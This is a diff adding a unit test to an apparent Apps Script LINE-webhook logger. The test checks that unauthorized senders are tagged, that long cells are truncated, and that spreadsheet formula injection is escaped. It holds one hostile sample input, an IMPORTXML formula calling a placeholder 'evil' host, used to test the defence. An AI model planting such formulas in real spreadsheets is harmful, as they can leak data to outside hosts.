@@ -113,3 +113,19 @@ test("T9-6: buildLineReplyPayload_ and formatWebhookStatusText_ produce valid ou
   assert.match(statusText, /0\.60×/);
   assert.match(statusText, /無需再平衡/);
 });
+
+test("T9-7: buildWebhookLogRow_ and sanitizeWebhookLogCell_ guard formula injection and tag unauthorized senders", () => {
+  const { ctx } = loadGasContext();
+  const ts = "2026-12-31T01:30:00Z";
+
+  const authRow = plain(ctx.buildWebhookLogRow_(ts, "U_PRIMARY_1111111111", { authorized: true, account: "Acct1" }, "message", "今日總覽", "overview"));
+  assert.deepEqual(authRow, [ts, "U_PRIMARY_1111111111", "Acct1", "message", "今日總覽", "overview"]);
+
+  const unauthRow = plain(ctx.buildWebhookLogRow_(ts, "U_NEW_FAMILY_9999", { authorized: false }, "message", "=IMPORTXML(\"http://evil\")", "unauthorized"));
+  assert.equal(unauthRow[2], "UNAUTHORIZED");
+  assert.equal(unauthRow[4], "'=IMPORTXML(\"http://evil\")");
+  assert.equal(unauthRow[5], "unauthorized");
+
+  const longText = "A".repeat(250);
+  assert.equal(ctx.sanitizeWebhookLogCell_(longText).length, 200);
+});
